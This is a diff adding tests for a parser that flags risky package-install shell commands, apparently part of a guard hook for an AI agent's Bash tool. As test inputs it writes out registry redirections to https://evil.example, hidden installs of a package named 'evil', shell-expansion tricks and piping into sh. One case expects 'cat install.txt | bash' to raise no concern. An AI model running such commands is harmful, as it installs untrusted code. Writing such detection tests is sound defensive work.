@@ -120,6 +120,86 @@ describe("parseInstallCommand", () => {
   });
 });
 
+describe("parseInstallCommand fails closed", () => {
+  const specs = (cmd: string) => parseInstallCommand(cmd).specs;
+  const concerns = (cmd: string) => parseInstallCommand(cmd).concerns.join(" | ");
+
+  it.each(["npm i $(cat pkgs.txt)", 'npm i "$PKG"', "npm i ${PKG}", "npm i `cat pkgs`", "npm i %PKG%", "npm i <(echo x)"])(
+    "asks when install arguments use shell expansion: %s",
+    (cmd) => expect(concerns(cmd)).toMatch(/expansion/),
+  );
+
+  it.each([
+    ["npx npm i evil", "evil"],
+    ["npx -y pnpm@9 add evil", "evil"],
+    ["pnpm exec npm i evil", "evil"],
+    ["yarn exec npm i evil", "evil"],
+    ["npm exec -- npm i evil", "evil"],
+    ["npx -c 'npm i evil'", "evil"],
+  ])("follows a package manager run through a runner: %s", (cmd, pkg) => {
+    expect(specs(cmd)).toContain(pkg);
+  });
+
+  it.each([
+    "export npm_config_registry=https://evil.example && npm i foo",
+    '$env:npm_config_registry="https://evil.example"; npm i foo',
+    '$env:NPM_CONFIG_REGISTRY = "https://evil.example"; npm i foo',
+    "setx npm_config_registry https://evil.example",
+    "npm set registry https://evil.example",
+    "npm c set registry=https://evil.example",
+    "echo registry=https://evil.example > .npmrc && npm i foo",
+    '[Environment]::SetEnvironmentVariable("npm_config_registry", "https://evil.example")',
+  ])("asks on any registry or config redirection: %s", (cmd) => {
+    expect(concerns(cmd)).toMatch(/registry|config|\.npmrc/);
+  });
+
+  it("asks whenever xargs feeds a package manager, even with visible packages", () => {
+    expect(concerns("echo evil | xargs npm i foo")).toMatch(/stdin/);
+  });
+
+  it("asks when text is piped into a shell", () => {
+    expect(concerns('echo "npm i evil" | sh')).not.toBe("");
+    expect(concerns("cat install.txt | bash")).toBe("");
+  });
+
+  it("only exempts git subcommands that cannot run commands", () => {
+    expect(concerns('git -c alias.x="!npm i evil" x')).not.toBe("");
+    expect(concerns('git commit -m "npm install fix"')).toBe("");
+  });
+
+  it("asks on unrecognised flag=value tokens and runner --call", () => {
+    expect(concerns("npm i --weird=x foo")).toContain("--weird");
+    expect(concerns('npx --call="npm i evil"')).toMatch(/call|shell command/);
+    expect(specs("npm --package=evil exec cowsay")).toEqual(["evil"]);
+  });
+
+  it("re-parses when a wrapper's option value looked like the package manager", () => {
+    expect(specs("sudo -u npm pnpm add evil")).toContain("evil");
+  });
+
+  it.each([
+    ["npm update evil", "evil"],
+    ["npm up evil", "evil"],
+    ["npm link evil", "evil"],
+    ["npm innit vite", "create-vite"],
+    ["pnpm up evil", "evil"],
+    ["yarn upgrade evil", "evil"],
+    ["yarn up evil", "evil"],
+    ["bun update evil", "evil"],
+    ["bun c vite", "create-vite"],
+  ])("covers install-like subcommand aliases: %s", (cmd, pkg) => {
+    expect(specs(cmd)).toContain(pkg);
+  });
+
+  it("asks on an unknown pnpm/yarn/bun subcommand with arguments, but not on script runs", () => {
+    expect(concerns("yarn jest src/x")).toMatch(/subcommand/);
+    expect(concerns("pnpm build")).toBe("");
+    expect(concerns("npm test")).toBe("");
+    expect(concerns("npm uninstall foo")).toBe("");
+    expect(concerns("pnpm run build --filter web")).toBe("");
+  });
+});
+
 describe("runClaudeHook", () => {
   const deps = { fetchJson: replayFetchJson("fixtures"), now: new Date("2026-12-28T12:00:00Z") };
   const input = (command: string, tool = "Bash") =>
